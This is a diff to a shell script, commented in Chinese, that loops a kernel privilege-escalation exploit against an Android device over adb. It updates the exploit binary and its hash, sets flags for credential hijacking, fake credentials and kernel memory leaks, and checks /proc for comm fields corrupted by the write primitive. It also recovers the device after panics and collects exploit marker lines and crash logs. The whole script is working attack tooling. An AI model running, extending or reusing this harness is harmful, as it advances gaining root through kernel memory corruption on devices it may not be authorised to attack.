@@ -4,7 +4,7 @@
 cd "$(dirname "$0")/../.." || exit 1
 MAX=${1:-200}; DEV=192.168.31.142:5555
 MINUP=${MINUP:-70}   # ★A611b: 三星经验——开机 <120s 时写窗口关闭(ret=0)，必须等够 boot quiet window
-BIN=tmp/root/bin/glf.p140; EXP=300c39ad721e0212788edbb5ec1f6113
+BIN=tmp/root/bin/glf.p143; EXP=db7733c25789a52b491ac7786fffe2e0
 LOG=tmp/root/credhack_attempts.log
 BASE="$(grep -oP 'ENVS="\K[^"]+' tmp/root/stage7.sh | tr ' ' '\n' | grep -vE '^G12_(T2_DELAY|CREDHIJACK|OWNER_TASK|LM_WAITER)' | tr '\n' ' ')"
 E="$BASE G12_T2_DELAY=500 G12_FAKE_CRED_LOW=1 G12_LM_FAKE2=1 G12_TREE_ROOT=1 G12_COMM_SELF_CHECK=1 G12_LEAK_IN_W=1 G12_TASK_FROM_CUR=1 G12_MMAP_EV=1"
@@ -29,7 +29,7 @@ for A in $(seq 1 $MAX); do
   done
   echo "ev=$(timeout 8 adb -s $DEV shell 'od -A n -t x4 /data/local/tmp/gl_ev.bin 2>/dev/null|head -2|tr -s " "' 2>/dev/null|tr -d '\r'|tr '\n' ' ')" >> $LOG
   # ★A643: 显式抓判据行（tail -3 会截掉 selfcomm/maincomm）
-  echo "mark=$(timeout 12 adb -s $DEV shell 'grep -aE "fakecredlow|selfcomm|maincomm|trig-verify|trig-ret|fv-done" /data/local/tmp/gl12.log 2>/dev/null' 2>/dev/null|tr -d '\r'|tr '\n' '|')" >> $LOG
+
   # ★A646: 空 comm 也必须报（WRITE_VAL=0 落地后 comm 首字节归零 ⇒ 读出来是空）。
   # 用 cmdline 非空过滤掉"正在退出的进程"这类噪声。
   BAD=$(timeout 25 adb -s $DEV shell 'for p in /proc/[0-9]*; do c=$(cat $p/comm 2>/dev/null); [ -d "$p" ] || continue; if [ -z "$c" ]; then cl=$(tr -d "\0" < $p/cmdline 2>/dev/null); [ -n "$cl" ] && echo "${p#/proc/}:EMPTY(cmdline=$cl)"; else case "$c" in *[![:print:]]*) echo "${p#/proc/}:$(printf %s "$c" | od -An -tx1 | head -1)";; esac; fi; done' 2>/dev/null|tr -d '\r'|head -3)
@@ -47,6 +47,8 @@ for A in $(seq 1 $MAX); do
   for _w in $(seq 1 30); do adb connect $DEV >/dev/null 2>&1
     POK=$(timeout 6 adb -s $DEV shell 'cut -d. -f1 /proc/uptime' 2>/dev/null|tr -d '\r')
     [ -n "$POK" ] && break; sleep 10; done
+  # ★A654: mark() 是 fsync 落盘的，panic 后仍在 —— 必须在"等设备回来"之后再读，否则恒为空
+  echo "mark=$(timeout 15 adb -s $DEV shell 'grep -aE "fakecredlow|selfcomm|maincomm|trig-verify|trig-ret|fv-done|w-uid|w-leak|gtask-relink|gu-HIT|gu-keep|leak-start|x8-cred" /data/local/tmp/gl12.log 2>/dev/null' 2>/dev/null|tr -d '\r'|tr '\n' '|')" >> $LOG
   N=$(timeout 12 adb -s $DEV shell 'ls -t /data/log/dumpstate_lastkmsg_*_KP.log.gz 2>/dev/null|head -1'|tr -d '\r')
   if [ -n "$N" ]; then
     KB=$(basename "$N")
